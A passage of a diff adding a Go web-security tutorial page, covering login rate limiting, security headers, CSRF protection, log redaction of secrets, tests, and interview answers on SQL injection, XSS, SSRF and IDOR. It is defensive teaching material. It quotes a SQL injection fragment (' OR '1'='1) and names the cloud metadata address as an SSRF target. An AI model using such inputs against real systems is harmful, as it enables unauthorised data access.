+			if now.Sub(v.seen) &gt; 10*time.Minute {
+				delete(l.byIP, k)
+			}
+		}
+		l.lastGC = now
+	}
+	v, ok := l.byIP[ip]
+	if !ok {
+		// A token bucket: 5 tokens, refilled one every 12 seconds.
+		v = &amp;visitor{lim: rate.NewLimiter(rate.Every(time.Minute/time.Duration(l.perMin)), l.perMin)}
+		l.byIP[ip] = v
+	}
+	v.seen = now
+	res := v.lim.ReserveN(now, 1)
+	if d := res.DelayFrom(now); d &gt; 0 {
+		res.CancelAt(now) // don&#39;t use up a token we&#39;re refusing
+		return d
+	}
+	return 0
+}
+
+// limitLogins answers 429 Too Many Requests to an IP address that tries
+// to log in too often.
+func (a *api) limitLogins(next http.Handler) http.Handler {
+	return http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		if r.Method == http.MethodPost &amp;&amp; r.URL.Path == &#34;/v1/login&#34; {
+			// RemoteAddr is the address that connected to us. Behind a
+			// load balancer, use the header it sets instead, but only one
+			// you trust: anyone can send an X-Forwarded-For header.
+			ip, _, _ := net.SplitHostPort(r.RemoteAddr)
+			if d := a.logins.wait(ip, time.Now()); d &gt; 0 {
+				w.Header().Set(&#34;Retry-After&#34;, strconv.Itoa(int(math.Ceil(d.Seconds()))))
+				writeProblem(w, http.StatusTooManyRequests, &#34;too many login attempts; try again in a minute&#34;)
+				return
+			}
+		}
+		next.ServeHTTP(w, r)
+	})
+}
+
+// secretKeys are log field names whose values must never be written.
+var secretKeys = []string{&#34;password&#34;, &#34;token&#34;, &#34;cookie&#34;, &#34;authorization&#34;, &#34;secret&#34;}
+
+// RedactSecrets is a slog ReplaceAttr function: any field whose name
+// contains a secret word is logged as &#34;[redacted]&#34;. It&#39;s a safety net
+// for a careless log line; the real rule is never to log secrets.
+func RedactSecrets(groups []string, a slog.Attr) slog.Attr {
+	k := strings.ToLower(a.Key)
+	for _, s := range secretKeys {
+		if strings.Contains(k, s) {
+			return slog.String(a.Key, &#34;[redacted]&#34;)
+		}
+	}
+	return a
+}
+</code></pre></figure></li>
+    <li>In <code>httpapi/server.go</code>, add the limiter to <code>api</code>, create it in <code>New</code>, and add three layers. <code>http.NewCrossOriginProtection</code> (Go 1.25+) refuses POSTs that a browser marks as coming from another site:
+      <figure class="code" data-in="shop/part-07/httpapi/server.go"><pre><code class="language-go">	log   *slog.Logger
+
+	logins *loginLimiter // Topic 44
+}
+// ...
+	a := &amp;api{svc: svc, store: store, log: log}
+	a.logins = newLoginLimiter(5) // Topic 44: 5 login tries a minute per IP
+	mux := http.NewServeMux()
+// ...
+	var h http.Handler = mux
+	h = securityHeaders(h)                         // Topic 44
+	h = http.NewCrossOriginProtection().Handler(h) // Topic 44: Go 1.25+, refuses cross-site POSTs (CSRF)
+	h = a.limitLogins(h)                           // Topic 44
+	// requestID is outermost, so the log and the recoverer both see the ID.
+</code></pre></figure></li>
+    <li>Add <code>httpapi/security_test.go</code> and run it. The last test signs up and logs in through the API, then searches the log for the password and the session token:
+      <figure class="code" data-src="shop/part-07/httpapi/security_test.go"><pre><code class="language-go">package httpapi
+
+import (
+	&#34;bytes&#34;
+	&#34;log/slog&#34;
+	&#34;net/http&#34;
+	&#34;net/http/httptest&#34;
+	&#34;strings&#34;
+	&#34;testing&#34;
+
+	&#34;github.com/you/dukaan/checkout&#34;
+)
+
+func TestSecurityHeaders(t *testing.T) {
+	w := newShop(t).do(t, &#34;GET&#34;, &#34;/v1/products/TEA-01&#34;, &#34;&#34;)
+	for name, want := range map[string]string{
+		&#34;X-Content-Type-Options&#34;:    &#34;nosniff&#34;,
+		&#34;X-Frame-Options&#34;:           &#34;DENY&#34;,
+		&#34;Referrer-Policy&#34;:           &#34;no-referrer&#34;,
+		&#34;Content-Security-Policy&#34;:   &#34;default-src &#39;none&#39;; frame-ancestors &#39;none&#39;&#34;,
+		&#34;Strict-Transport-Security&#34;: &#34;max-age=63072000; includeSubDomains&#34;,
+		&#34;Cache-Control&#34;:             &#34;no-store&#34;,
+	} {
+		if got := w.Header().Get(name); got != want {
+			t.Errorf(&#34;%s = %q, want %q&#34;, name, got, want)
+		}
+	}
+}
+
+func TestCrossSiteBlocked(t *testing.T) {
+	s := newShop(t)
+	// A browser on another site submitting a form to the shop, with the
+	// customer&#39;s cookie attached: classic CSRF.
+	w := s.do(t, &#34;POST&#34;, &#34;/v1/orders&#34;, `{&#34;lines&#34;:[{&#34;sku&#34;:&#34;TEA-01&#34;,&#34;qty&#34;:1}]}`, &#34;Sec-Fetch-Site&#34;, &#34;cross-site&#34;)
+	if w.Code != http.StatusForbidden {
+		t.Errorf(&#34;cross-site POST = %d, want 403&#34;, w.Code)
+	}
+	if w := s.do(t, &#34;GET&#34;, &#34;/v1/products/TEA-01&#34;, &#34;&#34;, &#34;Sec-Fetch-Site&#34;, &#34;cross-site&#34;); w.Code != http.StatusOK {
+		t.Errorf(&#34;cross-site GET = %d, want 200 (reading is safe)&#34;, w.Code)
+	}
+}
+
+func TestLoginRateLimited(t *testing.T) {
+	s := newShop(t) // newShop logged in once already: 1 of the 5
+	s.cookie = nil
+	body := `{&#34;email&#34;:&#34;test@example.com&#34;,&#34;password&#34;:&#34;wrong password&#34;}`
+	for i := range 4 {
+		if w := s.do(t, &#34;POST&#34;, &#34;/v1/login&#34;, body); w.Code != http.StatusUnauthorized {
+			t.Fatalf(&#34;try %d = %d, want 401&#34;, i+2, w.Code)
+		}
+	}
+	w := s.do(t, &#34;POST&#34;, &#34;/v1/login&#34;, body)
+	if w.Code != http.StatusTooManyRequests || w.Header().Get(&#34;Retry-After&#34;) == &#34;&#34; {
+		t.Fatalf(&#34;6th try = %d (Retry-After %q), want 429 with Retry-After&#34;, w.Code, w.Header().Get(&#34;Retry-After&#34;))
+	}
+	// Someone else, on another IP address, isn&#39;t affected.
+	req := httptest.NewRequest(&#34;POST&#34;, &#34;/v1/login&#34;, strings.NewReader(body))
+	req.RemoteAddr = &#34;198.51.100.7:5555&#34;
+	other := httptest.NewRecorder()
+	s.h.ServeHTTP(other, req)
+	if other.Code != http.StatusUnauthorized {
+		t.Errorf(&#34;another IP = %d, want 401&#34;, other.Code)
+	}
+}
+
+func TestLogsRedactSecrets(t *testing.T) {
+	var logs bytes.Buffer
+	log := slog.New(slog.NewJSONHandler(&amp;logs, &amp;slog.HandlerOptions{ReplaceAttr: RedactSecrets}))
+	log.Info(&#34;debugging&#34;, &#34;password&#34;, &#34;hunter2hunter2&#34;, &#34;token&#34;, &#34;abc123&#34;, &#34;Cookie&#34;, &#34;dukaan_session=xyz&#34;, &#34;user&#34;, &#34;asha&#34;)
+	if out := logs.String(); strings.Contains(out, &#34;hunter2&#34;) || strings.Contains(out, &#34;abc123&#34;) || strings.Contains(out, &#34;xyz&#34;) || !strings.Contains(out, &#34;asha&#34;) {
+		t.Errorf(&#34;log = %s: secrets must be [redacted], other fields kept&#34;, out)
+	}
+
+	// A whole signup and login through the API leaves no password or token in the log.
+	logs.Reset()
+	s := newShop(t)
+	svc := &amp;checkout.Service{Store: s.store, Payments: s.pay}
+	s.h = New(svc, s.store, log)
+	c := s.login(t, &#34;ravi@example.com&#34;, &#34;ravi&#39;s secret pw&#34;)
+	if out := logs.String(); strings.Contains(out, &#34;ravi&#39;s secret pw&#34;) || strings.Contains(out, c.Value) {
+		t.Errorf(&#34;the log holds a password or session token:\n%s&#34;, out)
+	}
+}
+</code></pre>
+<pre class="output" data-test="shop/part-07/httpapi" data-test-run="TestSecurityHeaders|TestCrossSiteBlocked|TestLoginRateLimited|TestLogsRedactSecrets">=== RUN   TestSecurityHeaders
+--- PASS: TestSecurityHeaders
+=== RUN   TestCrossSiteBlocked
+--- PASS: TestCrossSiteBlocked
+=== RUN   TestLoginRateLimited
+--- PASS: TestLoginRateLimited
+=== RUN   TestLogsRedactSecrets
+--- PASS: TestLogsRedactSecrets
+PASS
+ok  	github.com/you/dukaan/httpapi</pre></figure></li>
+  </ol>
+  <p class="build-stuck">Stuck? Compare with <code>code/shop/part-07</code> in the guide's folder.</p>
+</section>
+
+<section id="interview">
+  <h2>Interview questions</h2>
+  <details class="qa" data-level="fresher"><summary>What is SQL injection, and how do you prevent it in Go?</summary><div class="answer">
+    <p><b>Short answer:</b> user input changing the meaning of a SQL statement; prevent it by always passing values as placeholders (<code>$1</code>), never by joining strings.</p>
+    <p>Attacker input changes the structure of a SQL query because it was concatenated into the SQL text, as in <code>' OR '1'='1</code>. Prevent it with parameterized queries: <code>db.QueryContext(ctx, "… WHERE email = $1", email)</code>, where the value is sent separately and treated only as data. For identifiers that can't be parameterized (column names, sort order), use an allowlist. ORMs and query builders help, but raw-SQL escape hatches need the same care.</p>
+  </div></details>
+  <details class="qa" data-level="fresher"><summary>What is XSS, and how does Go help prevent it?</summary><div class="answer">
+    <p><b>Short answer:</b> an attacker's script running in your users' browsers; <code>html/template</code> escapes values automatically, based on where they appear.</p>
+    <p>Cross-site scripting: attacker-controlled content is rendered into a page as markup or script, so it runs in victims' browsers (stealing sessions, acting as them). Go's <code>html/template</code> automatically escapes data according to context: HTML text, attributes, URLs (blocking <code>javascript:</code>), and JavaScript and CSS. Use it for all HTML, never <code>text/template</code> or string concatenation, avoid <code>template.HTML</code> on user input, and add a Content-Security-Policy header as defense in depth.</p>
+  </div></details>
+  <details class="qa" data-level="fresher"><summary>Why must tokens come from <code>crypto/rand</code> and not <code>math/rand</code>?</summary><div class="answer">
+    <p><b>Short answer:</b> because <code>math/rand</code> output can be predicted; <code>crypto/rand</code> can't, so attackers can't guess tokens.</p>
+    <p><code>math/rand</code> is a fast pseudo-random generator designed for simulations. Its output is predictable from the seed or observed values, so session IDs, reset tokens or API keys from it can be guessed. <code>crypto/rand</code> reads from the OS's cryptographically secure source. Use <code>rand.Text()</code> (Go 1.24) or <code>rand.Read</code> into a byte slice, then encode it.</p>
+  </div></details>
+  <details class="qa" data-level="fresher"><summary>What is CSRF, and when is an API vulnerable to it?</summary><div class="answer">
+    <p><b>Short answer:</b> another site making a user's browser send a data-changing request with their cookies; APIs that authenticate with cookies are at risk.</p>
+    <p>Cross-site request forgery: a malicious site makes the victim's browser send a state-changing request to your site, and the browser automatically attaches the victim's cookies. APIs using cookie-based sessions are vulnerable. APIs using <code>Authorization: Bearer</code> headers mostly aren't, because browsers don't add those automatically. Defenses: <code>SameSite=Lax</code>/<code>Strict</code> cookies, <code>http.CrossOriginProtection</code> (checks <code>Sec-Fetch-Site</code> and <code>Origin</code>), anti-CSRF tokens for older browsers, and never changing state on GET.</p>
+  </div></details>
+  <details class="qa" data-level="mid"><summary>What is IDOR, and how do you prevent it systematically?</summary><div class="answer">
+    <p><b>Short answer:</b> letting a user reach an object just by changing its ID in the URL; prevent it by checking ownership in every query and testing it on every endpoint.</p>
+    <p>Insecure Direct Object Reference: an endpoint accepts an object ID and returns or modifies it without checking that the caller may access it, so changing the ID exposes other users' data. Prevent it by scoping every data access by the authenticated principal (<code>WHERE id = $1 AND tenant_id = $2</code>) in the repository layer so it can't be forgotten, denying by default, returning 404 for objects you don't own, and adding authorization tests for every endpoint. Non-guessable IDs (UUIDs) reduce discovery but are not access control.</p>
+  </div></details>
+  <details class="qa" data-level="mid"><summary>How do you prevent path traversal when serving user-requested files?</summary><div class="answer">
+    <p><b>Short answer:</b> use <code>os.Root</code> (or <code>filepath.IsLocal</code>) to keep paths inside one folder, or better, look files up by random IDs.</p>
+    <p>Don't build paths from user input when you can avoid it: map an opaque ID to a stored path. If you must accept names, open them through <code>os.Root</code> (Go 1.24), which confines all operations to a directory and rejects <code>..</code> and symlink escapes, or reject names where <code>filepath.IsLocal</code> is false. <code>http.FileServer</code> with <code>http.Dir</code> already cleans paths. <code>filepath.Join</code> alone isn't a boundary.</p>
+  </div></details>
+  <details class="qa" data-level="mid"><summary>What is SSRF, and how would you defend a "fetch this URL" feature?</summary><div class="answer">
+    <p><b>Short answer:</b> tricking your server into requesting internal addresses; check the real IP when connecting, block private ranges, and allow-list destinations.</p>
+    <p>Server-side request forgery: the attacker makes your server send requests to destinations it can reach but they can't, such as the cloud metadata service (<code>169.254.169.254</code>, which can leak credentials), internal admin APIs, or localhost. Defense: allowlist schemes and ports, resolve and check the IP at dial time (<code>net.Dialer.Control</code> rejecting private, loopback, link-local and unique-local addresses), re-check on redirects or disable them, set timeouts and size limits, run the fetcher in a network-restricted environment, and require IMDSv2 on AWS.</p>
+  </div></details>
+  <details class="qa" data-level="mid"><summary>How do you verify a webhook is genuine?</summary><div class="answer">
+    <p><b>Short answer:</b> check the sender's HMAC signature over the raw body with <code>hmac.Equal</code>, and reject old timestamps to stop replays.</p>
+    <p>The sender signs the raw body (often with a timestamp) using HMAC-SHA256 and a shared secret, and puts the signature in a header. You recompute the HMAC over the exact raw bytes, before JSON parsing, and compare with <code>hmac.Equal</code> (constant time). Reject old timestamps to stop replays, and process events idempotently (Topic 42) because senders retry.</p>
+  </div></details>
+  <details class="qa" data-level="mid"><summary>Which security headers should a Go web service set?</summary><div class="answer">
+    <p><b>Short answer:</b> HSTS, Content-Security-Policy, <code>X-Content-Type-Options: nosniff</code>, Referrer-Policy, and <code>frame-ancestors</code>.</p>
+    <p><code>Strict-Transport-Security</code> (force HTTPS), <code>Content-Security-Policy</code> (restrict script sources and framing with <code>frame-ancestors</code>), <code>X-Content-Type-Options: nosniff</code>, <code>Referrer-Policy</code>, and correct <code>Content-Type</code>. Cookies get <code>HttpOnly</code>, <code>Secure</code> and <code>SameSite</code>. CORS stays strict: an allowlist of origins, and never reflecting arbitrary origins together with credentials. Set them in one middleware so no handler forgets.</p>
+  </div></details>
+  <details class="qa" data-level="experienced"><summary>What is a timing attack, and where does it matter in a backend?</summary><div class="answer">
+    <p><b>Short answer:</b> working out a secret by measuring how long comparisons take; it matters when checking tokens, API keys and signatures.</p>
+    <p>Comparing secrets byte by byte with <code>==</code> can stop at the first mismatch, so response time leaks how many leading bytes were correct. Over many requests an attacker can recover the secret. It matters for API keys, HMAC signatures, reset tokens and password checks. Use <code>crypto/subtle.ConstantTimeCompare</code> or <code>hmac.Equal</code>, and use password hashing libraries (bcrypt and argon2 compare in constant time). Also avoid user enumeration through timing: hash a dummy password when the user doesn't exist.</p>
+  </div></details>
+  <details class="qa" data-level="experienced"><summary>How would you build security into a Go team's development process?</summary><div class="answer">
+    <p><b>Short answer:</b> threat modeling, secure defaults in shared code, linters and <code>govulncheck</code> in CI, security tests, code review, and regular dependency updates.</p>
+    <p>Secure defaults in shared libraries (an HTTP client with timeouts and an SSRF-safe dialer, server middleware with headers, limits and CSRF, repositories that require a tenant ID). In CI: <code>go vet</code>, <code>gosec</code> or <code>golangci-lint</code> security rules, <code>govulncheck</code>, secret scanning, and dependency update bots. Threat modeling for new features, authorization tests per endpoint, a security review checklist on PRs, least-privilege service accounts and database users, audit logging, and periodic penetration tests with tracked remediation.</p>
+  </div></details>
+  <details class="qa" data-level="experienced"><summary>How do you handle secrets in a Go service?</summary><div class="answer">
+    <p><b>Short answer:</b> load them from the environment or a secret manager, never commit them, never log them, give each service only what it needs, and change them regularly.</p>
+    <p>Never in code or the repository (scan for them). Inject at runtime from a secret manager (Vault, AWS Secrets Manager, Kubernetes secrets with encryption at rest) via environment variables or mounted files. Load and validate once at startup (Topic 39). Wrap them in types whose <code>String</code> or <code>LogValue</code> redacts, so they can't leak into logs. Rotate regularly and support two valid keys during rotation. Scope each service to only the secrets it needs, and audit access.</p>
+  </div></details>
+</section>
+
+<section id="recap">
+  <h2>Recap</h2>
+  <ul>
+    <li>Keep data out of code: SQL placeholders, <code>exec.Command</code> with separate arguments, <code>html/template</code>.</li>
+    <li>Check permission on every object (IDOR is the #1 risk). Return 404 for objects the caller doesn't own.</li>
+    <li><code>os.Root</code> for files named by users. SSRF checks on the IP you actually connect to.</li>
+    <li><code>crypto/rand</code> for tokens, <code>hmac.Equal</code> or <code>subtle</code> for comparing secrets.</li>
+    <li>Middleware for headers, CSRF (<code>CrossOriginProtection</code>), body limits and rate limits. <code>govulncheck</code> in CI.</li>
+  </ul>
+</section>
+</main>
+</body>
+</html>
